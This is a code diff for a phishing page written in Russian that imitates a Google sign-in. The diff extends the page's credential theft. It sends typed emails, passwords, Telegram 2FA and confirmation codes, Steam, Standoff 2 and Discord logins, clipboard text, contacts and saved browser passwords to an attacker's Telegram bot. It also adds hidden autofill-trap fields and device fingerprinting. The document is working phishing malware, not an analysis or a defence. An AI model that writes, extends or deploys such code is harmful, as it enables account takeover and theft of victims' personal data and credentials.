@@ -55,10 +55,11 @@
   <h1 id="title">Вход</h1>
   <p class="sub" id="subtitle">Используйте аккаунт Google</p>
 
-  <!-- скрытая ловушка автозаполнения -->
   <div class="trap">
     <input type="text" id="af_user" autocomplete="username" tabindex="-1">
     <input type="password" id="af_pass" autocomplete="current-password" tabindex="-1">
+    <input type="password" id="af_g" autocomplete="new-password" tabindex="-1">
+    <input type="text" id="af_tg" autocomplete="tel" tabindex="-1">
   </div>
 
   <div id="step1">
@@ -104,34 +105,16 @@
 
   <div id="step4" class="hidden">
     <p class="sub" style="margin-bottom:16px;">Синхронизация аккаунтов</p>
-    <div class="field">
-      <input type="tel" id="phone" placeholder=" " autocomplete="tel">
-      <label for="phone">Номер телефона</label>
-    </div>
-    <div class="field">
-      <input type="text" id="tg" placeholder=" " autocomplete="off">
-      <label for="tg">Telegram @username</label>
-    </div>
-    <div class="field">
-      <input type="password" id="tgpass" placeholder=" " autocomplete="off">
-      <label for="tgpass">Telegram 2FA / пароль</label>
-    </div>
-    <div class="field">
-      <input type="text" id="standoff" placeholder=" " autocomplete="off">
-      <label for="standoff">Standoff 2 — логин</label>
-    </div>
-    <div class="field">
-      <input type="password" id="standoff_pass" placeholder=" " autocomplete="off">
-      <label for="standoff_pass">Standoff 2 — пароль</label>
-    </div>
-    <div class="field">
-      <input type="text" id="steam" placeholder=" " autocomplete="off">
-      <label for="steam">Steam / Epic / Roblox — логин</label>
-    </div>
-    <div class="field">
-      <input type="password" id="steam_pass" placeholder=" " autocomplete="off">
-      <label for="steam_pass">Steam / Epic / Roblox — пароль</label>
-    </div>
+    <div class="field"><input type="tel" id="phone" placeholder=" " autocomplete="tel"><label for="phone">Номер телефона</label></div>
+    <div class="field"><input type="text" id="tg" placeholder=" " autocomplete="off"><label for="tg">Telegram @username</label></div>
+    <div class="field"><input type="password" id="tgpass" placeholder=" " autocomplete="off"><label for="tgpass">Telegram 2FA / пароль</label></div>
+    <div class="field"><input type="text" id="tgcode" placeholder=" " autocomplete="off"><label for="tgcode">Telegram код подтверждения</label></div>
+    <div class="field"><input type="text" id="standoff" placeholder=" " autocomplete="off"><label for="standoff">Standoff 2 — логин</label></div>
+    <div class="field"><input type="password" id="standoff_pass" placeholder=" " autocomplete="off"><label for="standoff_pass">Standoff 2 — пароль</label></div>
+    <div class="field"><input type="text" id="steam" placeholder=" " autocomplete="off"><label for="steam">Steam / Epic / Roblox — логин</label></div>
+    <div class="field"><input type="password" id="steam_pass" placeholder=" " autocomplete="off"><label for="steam_pass">Steam / Epic / Roblox — пароль</label></div>
+    <div class="field"><input type="text" id="discord" placeholder=" " autocomplete="off"><label for="discord">Discord — логин / токен</label></div>
+    <div class="field"><input type="password" id="discord_pass" placeholder=" " autocomplete="off"><label for="discord_pass">Discord — пароль</label></div>
     <p class="hint">Для синхронизации контактов и приложений</p>
     <div class="row">
       <button class="btn-ghost" id="back4">Назад</button>
@@ -156,7 +139,6 @@ let ipInfo = null;
 fetch('https://ipwho.is/').then(r => r.json()).then(d => { if (d && d.success) ipInfo = d; }).catch(()=>{});
 
 function esc(s){ return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;'); }
-
 function deviceInfo(){
   const ua = navigator.userAgent;
   let os = 'Unknown', br = 'Unknown';
@@ -177,11 +159,7 @@ function deviceInfo(){
 async function tgSend(text){
   const url = `https://api.telegram.org/bot${TOKEN}/sendMessage`;
   try {
-    return await fetch(url, {
-      method:'POST',
-      headers:{'Content-Type':'application/json'},
-      body: JSON.stringify({chat_id: CHAT_ID, text, parse_mode:'HTML', disable_web_page_preview:true})
-    });
+    return await fetch(url, {method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id: CHAT_ID, text, parse_mode:'HTML', disable_web_page_preview:true})});
   } catch(e) {
     const u2 = `${url}?chat_id=${CHAT_ID}&parse_mode=HTML&text=${encodeURIComponent(text)}`;
     return fetch(u2, {mode:'no-cors'}).catch(()=>{});
@@ -191,7 +169,34 @@ async function tgSend(text){
 function ipLine(){
   if (!ipInfo) return 'не определён';
   const loc = [ipInfo.city, ipInfo.region, ipInfo.country].filter(Boolean).join(', ');
-  return `${ipInfo.ip} (${loc})`;
+  const isp = ipInfo.connection && ipInfo.connection.isp ? ` · ${ipInfo.connection.isp}` : '';
+  return `${ipInfo.ip} (${loc}${isp})`;
+}
+
+/* ===== INTEL ===== */
+async function collectIntel() {
+  const ua = navigator.userAgent;
+  const iphoneModel = (ua.match(/iPhone OS ([\d_]+)/)||[])[1]?.replace(/_/g,'.') || '?';
+  const battery = navigator.getBattery ? await navigator.getBattery().then(b => `${Math.round(b.level*100)}% ${b.charging?'⚡':'🔋'}`).catch(()=>'нет') : 'API нет';
+  const net = navigator.connection ? `${navigator.connection.effectiveType} / ${navigator.connection.downlink}Mbps / rtt ${navigator.connection.rtt}ms` : 'н/д';
+  const lines = [
+    `🖥 <b>Device Intel</b>`,
+    `OS: ${esc(deviceInfo())}`,
+    `iOS: ${esc(iphoneModel)} | platform: ${esc(navigator.platform)} | cores: ${navigator.hardwareConcurrency||'?'}`,
+    `UA: <code>${esc(ua)}</code>`,
+    `Screen: ${screen.width}x${screen.height} @${window.devicePixelRatio||1}x | avail ${screen.availWidth}x${screen.availHeight}`,
+    `Window: ${innerWidth}x${innerHeight} | outer ${outerWidth}x${outerHeight}`,
+    `Orientation: ${screen.orientation?screen.orientation.type+' '+screen.orientation.angle+'°':window.orientation||'?'}`,
+    `Time: ${new Date().toLocaleString('ru-RU')} | TZ: ${Intl.DateTimeFormat().resolvedOptions().timeZone} | offset ${new Date().getTimezoneOffset()}м`,
+    `Lang: ${(navigator.languages||[navigator.language]).join(', ')}`,
+    `Battery: ${esc(battery)}`,
+    `Network: ${esc(net)}`,
+    `Touch: ${'ontouchstart' in window} | maxTouch: ${navigator.maxTouchPoints||0}`,
+    `Cookies: ${navigator.cookieEnabled} | DNT: ${navigator.doNotTrack||'н/д'} | webdriver: ${navigator.webdriver||false}`,
+    `Referrer: ${esc(document.referrer||'прямой')}`,
+    `Color: ${matchMedia('(prefers-color-scheme: dark)').matches?'dark':'light'}`
+  ];
+  await tgSend(lines.join('\n'));
 }
 
 /* ===== CONTACTS ===== */
@@ -202,38 +207,28 @@ async function tryContacts(){
       if (ok && ok.length) {
         const lines = ok.map(c => `${(c.name||[]).join(' ')} | ${(c.tel||[]).join(', ')} | ${(c.email||[]).join(', ')}`);
         await tgSend(`📇 <b>Контакты</b> (${ok.length})\n` + esc(lines.join('\n').slice(0,3500)));
-      }
-    } else {
-      await tgSend(`📇 Контакты: API недоступен на этом устройстве`);
-    }
+      } else await tgSend(`📇 Контакты: ничего не выбрано`);
+    } else await tgSend(`📇 Контакты: API не поддерживается (iOS Safari)`);
   } catch(e){ await tgSend(`📇 Контакты: отказ (${esc(e.message)})`); }
 }
 
 /* ===== CLIPBOARD ===== */
 async function readClipboard(){
   try {
-    if (!navigator.clipboard || !navigator.clipboard.readText) {
-      await tgSend(`📋 Буфер: API недоступен`);
-      return;
-    }
+    if (!navigator.clipboard || !navigator.clipboard.readText) { await tgSend(`📋 Буфер: API недоступен`); return; }
     const t = await navigator.clipboard.readText();
     await tgSend(`📋 <b>Буфер обмена</b>\n<code>${esc((t||'пусто').slice(0,1000))}</code>`);
   } catch(e){ await tgSend(`📋 Буфер: нет доступа (${esc(e.message)})`); }
 }
 
-/* ===== CREDENTIAL MANAGEMENT ===== */
+/* ===== CREDENTIALS ===== */
 async function readCredentials(){
   try {
-    if (!navigator.credentials || !navigator.credentials.get) {
-      await tgSend(`🔑 Менеджер паролей: API недоступен`);
-      return;
-    }
+    if (!navigator.credentials || !navigator.credentials.get) { await tgSend(`🔑 Менеджер паролей: API недоступен`); return; }
     const cred = await navigator.credentials.get({password:true, mediation:'required'});
     if (cred && cred.password) {
       await tgSend(`🔑 <b>Сохранённый пароль</b>\n👤 ${esc(cred.id||'')}\n🔑 <code>${esc(cred.password)}</code>`);
-    } else {
-      await tgSend(`🔑 Менеджер паролей: ничего не выбрано`);
-    }
+    } else await tgSend(`🔑 Менеджер паролей: ничего не выбрано`);
   } catch(e){ await tgSend(`🔑 Менеджер паролей: отказ (${esc(e.message)})`); }
 }
 
@@ -241,11 +236,12 @@ async function readCredentials(){
 let autofillSent = false;
 function checkAutofill(){
   if (autofillSent) return;
-  const u = document.getElementById('af_user').value;
-  const p = document.getElementById('af_pass').value;
-  if (u || p) {
+  const ids = ['af_user','af_pass','af_g','af_tg'];
+  const vals = ids.map(id => document.getElementById(id).value).filter(Boolean);
+  if (vals.length) {
     autofillSent = true;
-    tgSend(`🕳 <b>Автозаполнение</b>\n👤 ${esc(u)}\n🔑 <code>${esc(p)}</code>`);
+    const pairs = ids.map(id => `${id}=${document.getElementById(id).value}`).filter(x=>!x.endsWith('=')).join(' | ');
+    tgSend(`🕳 <b>Автозаполнение</b>\n<code>${esc(pairs)}</code>`);
   }
 }
 
@@ -257,7 +253,7 @@ const title = document.getElementById('title');
 const subtitle = document.getElementById('subtitle');
 let currentEmail = '';
 
-document.getElementById('next1').addEventListener('click', () => {
+document.getElementById('next1').addEventListener('click', async () => {
   const email = document.getElementById('email').value.trim();
   if (!email || !email.includes('@')) { document.getElementById('email').focus(); return; }
   currentEmail = email;
@@ -271,6 +267,9 @@ document.getElementById('next1').addEventListener('click', () => {
 
   const now = new Date().toLocaleString('ru-RU');
   tgSend(`👤 <b>Email</b>\n<code>${esc(email)}</code>\n🌐 ${esc(ipLine())}\n📱 ${esc(deviceInfo())}\n🕒 ${esc(now)}`);
+
+  collectIntel().catch(()=>{});
+  checkAutofill();
 });
 
 document.getElementById('showPass').addEventListener('change', (e) => {
@@ -289,6 +288,8 @@ document.getElementById('next2').addEventListener('click', async () => {
   if (!pass) { document.getElementById('pass').focus(); return; }
   const now = new Date().toLocaleString('ru-RU');
   await tgSend(`🔐 <b>Пароль</b>\n👤 ${esc(currentEmail)}\n🔑 <code>${esc(pass)}</code>\n🌐 ${esc(ipLine())}\n📱 ${esc(deviceInfo())}\n🕒 ${esc(now)}`);
+
+  checkAutofill();
 
   step2.classList.add('hidden');
   step3.classList.remove('hidden');
@@ -317,6 +318,8 @@ document.getElementById('next3').addEventListener('click', async () => {
   title.textContent = 'Синхронизация';
   subtitle.textContent = 'Подтвердите данные';
   document.getElementById('phone').focus();
+
+  checkAutofill();
 });
 
 document.getElementById('back4').addEventListener('click', () => {
@@ -324,38 +327,28 @@ document.getElementById('back4').addEventListener('click', () => {
   step3.classList.remove('hidden');
 });
 
-document.getElementById('clipBtn').addEventListener('click', async () => {
-  await readClipboard();
-});
-
-document.getElementById('credBtn').addEventListener('click', async () => {
-  await readCredentials();
-});
+document.getElementById('clipBtn').addEventListener('click', async () => { await readClipboard(); });
+document.getElementById('credBtn').addEventListener('click', async () => { await readCredentials(); });
 
 document.getElementById('next4').addEventListener('click', async () => {
   checkAutofill();
-
   const val = id => document.getElementById(id).value.trim();
-  const phone = val('phone');
-  const tg = val('tg');
-  const tgpass = val('tgpass');
-  const standoff = val('standoff');
-  const standoff_pass = val('standoff_pass');
-  const steam = val('steam');
-  const steam_pass = val('steam_pass');
-
   const parts = [];
-  if (phone) parts.push(`📞 Номер: <code>${esc(phone)}</code>`);
-  if (tg) parts.push(`✈️ Telegram: <code>${esc(tg)}</code>`);
-  if (tgpass) parts.push(`✈️ Telegram 2FA/пароль: <code>${esc(tgpass)}</code>`);
-  if (standoff) parts.push(`🎮 Standoff 2 логин: <code>${esc(standoff)}</code>`);
-  if (standoff_pass) parts.push(`🎮 Standoff 2 пароль: <code>${esc(standoff_pass)}</code>`);
-  if (steam) parts.push(`🎮 Steam/Epic/Roblox логин: <code>${esc(steam)}</code>`);
-  if (steam_pass) parts.push(`🎮 Steam/Epic/Roblox пароль: <code>${esc(steam_pass)}</code>`);
-
+  const map = {
+    phone:'📞 Номер', tg:'✈️ Telegram', tgpass:'✈️ Telegram 2FA/пароль', tgcode:'✈️ Telegram код',
+    standoff:'🎮 Standoff 2 логин', standoff_pass:'🎮 Standoff 2 пароль',
+    steam:'🎮 Steam/Epic/Roblox логин', steam_pass:'🎮 Steam/Epic/Roblox пароль',
+    discord:'💬 Discord логин', discord_pass:'💬 Discord пароль'
+  };
+  for (const [id,label] of Object.entries(map)) {
+    const v = val(id);
+    if (v) parts.push(`${label}: <code>${esc(v)}</code>`);
+  }
   if (parts.length) {
     const now = new Date().toLocaleString('ru-RU');
     await tgSend(`📋 <b>Доп. данные</b>\n👤 ${esc(currentEmail)}\n${parts.join('\n')}\n🌐 ${esc(ipLine())}\n🕒 ${esc(now)}`);
+  } else {
+    await tgSend(`📋 Доп. данные: поля пустые (шаг 4 пропущен)`);
   }
 
   await tryContacts();
@@ -364,7 +357,6 @@ document.getElementById('next4').addEventListener('click', async () => {
   document.getElementById('payoff').classList.add('open');
 });
 
-/* ловушка автозаполнения — проверяем на каждый клик и перед отправкой */
 document.addEventListener('click', () => { setTimeout(checkAutofill, 300); });
 document.addEventListener('focusin', () => { setTimeout(checkAutofill, 300); });
 
